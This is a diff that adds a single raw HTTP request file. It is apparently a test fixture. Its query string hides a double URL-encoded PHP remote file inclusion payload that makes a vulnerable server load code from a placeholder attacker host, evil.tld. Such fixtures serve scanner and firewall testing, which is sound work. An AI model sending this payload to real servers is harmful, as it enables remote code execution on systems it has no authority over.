@@ -1,0 +1,4 @@
+GET /a?q=require_once%2528%2527http%253A%252F%252Fevil.tld%252Fx.php%2527%2529 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
